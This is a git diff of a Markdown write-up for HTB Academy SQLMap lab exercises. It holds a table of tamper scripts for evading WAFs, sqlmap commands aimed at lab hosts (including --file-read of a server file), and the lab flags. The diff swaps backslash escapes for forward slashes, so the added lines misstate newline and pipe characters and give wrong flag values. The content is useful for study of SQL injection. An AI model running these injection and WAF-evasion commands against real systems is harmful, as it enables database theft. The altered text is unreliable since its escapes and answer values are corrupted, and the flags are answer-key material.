@@ -1,4 +1,4 @@
----
+﻿---
 icon: database
 ---
 
@@ -108,13 +108,13 @@ Tamper scripts can modify any part of the request, although the majority change 
 | `percentage`                | Adds a percentage sign (`%`) in front of each character (e.g. SELECT -> %S%E%L%E%C%T)                                            |
 | `plus2concat`               | Replaces plus operator (`+`) with (MsSQL) function CONCAT() counterpart                                                          |
 | `randomcase`                | Replaces each keyword character with random case value (e.g. SELECT -> SEleCt)                                                   |
-| `space2comment`             | Replaces space character ( ) with comments \`/                                                                                   |
-| `space2dash`                | Replaces space character ( ) with a dash comment (`--`) followed by a random string and a new line (`\n`)                        |
-| `space2hash`                | Replaces (MySQL) instances of space character ( ) with a pound character (`#`) followed by a random string and a new line (`\n`) |
+| `space2comment`             | Replaces space character ( ) with comments /`/                                                                                   |
+| `space2dash`                | Replaces space character ( ) with a dash comment (`--`) followed by a random string and a new line (`/n`)                        |
+| `space2hash`                | Replaces (MySQL) instances of space character ( ) with a pound character (`#`) followed by a random string and a new line (`/n`) |
 | `space2mssqlblank`          | Replaces (MsSQL) instances of space character ( ) with a random blank character from a valid set of alternate characters         |
 | `space2plus`                | Replaces space character ( ) with plus (`+`)                                                                                     |
 | `space2randomblank`         | Replaces space character ( ) with a random blank character from a valid set of alternate characters                              |
-| `symboliclogical`           | Replaces AND and OR logical operators with their symbolic counterparts (`&&` and `\|\|`)                                         |
+| `symboliclogical`           | Replaces AND and OR logical operators with their symbolic counterparts (`&&` and `/|/|`)                                         |
 | `versionedkeywords`         | Encloses each non-function keyword with (MySQL) versioned comment                                                                |
 | `versionedmorekeywords`     | Encloses each keyword with (MySQL) versioned comment                                                                             |
 
@@ -134,7 +134,7 @@ The other bypass mechanisms is the `HTTP parameter pollution` (`HPP`), where pay
 sqlmap -r case8.txt --csrf-token="t0ken" --batch --dump
 ```
 
-* HTB{y0u\_h4v3\_b33n\_c5rf\_70k3n1z3d}
+* HTB{y0u/_h4v3/_b33n/_c5rf/_70k3n1z3d}
 
 </details>
 
@@ -146,7 +146,7 @@ sqlmap -r case8.txt --csrf-token="t0ken" --batch --dump
 sqlmap -u "http://154.57.164.83:30089/case9.php?id=1&uid=3493886214" --randomize=uid --batch --dump
 ```
 
-* HTB{700\_much\_r4nd0mn355\_f0r\_my\_74573}
+* HTB{700/_much/_r4nd0mn355/_f0r/_my/_74573}
 
 </details>
 
@@ -158,7 +158,7 @@ sqlmap -u "http://154.57.164.83:30089/case9.php?id=1&uid=3493886214" --randomize
 sqlmap -r case10.txt --batch --random-agent --dump
 ```
 
-* HTB{y37\_4n07h3r\_r4nd0m1z3}
+* HTB{y37/_4n07h3r/_r4nd0m1z3}
 
 </details>
 
@@ -170,7 +170,7 @@ sqlmap -r case10.txt --batch --random-agent --dump
 sqlmap -r case11.txt --batch --tamper=between -D testdb -T flag11 --dump
 ```
 
-* HTB{5p3c14l\_ch4r5\_n0\_m0r3}
+* HTB{5p3c14l/_ch4r5/_n0/_m0r3}
 
 </details>
 
@@ -453,7 +453,7 @@ As we can see, this time SQLMap successfully dropped us into an easy interactive
 sqlmap -u "http://154.57.164.64:32497/?id=1" --file-read="/var/www/html/flag.txt"
 ```
 
-* HTB{5up3r\_u53r5\_4r3\_p0w3rful!}
+* HTB{5up3r/_u53r5/_4r3/_p0w3rful!}
 
 </details>
 
@@ -471,6 +471,6 @@ find / -name "*flag*" 2>/dev/null
 cat /flag.txt
 ```
 
-* HTB{n3v3r\_run\_db\_45\_db4}
+* HTB{n3v3r/_run/_db/_45/_db4}
 
 </details>
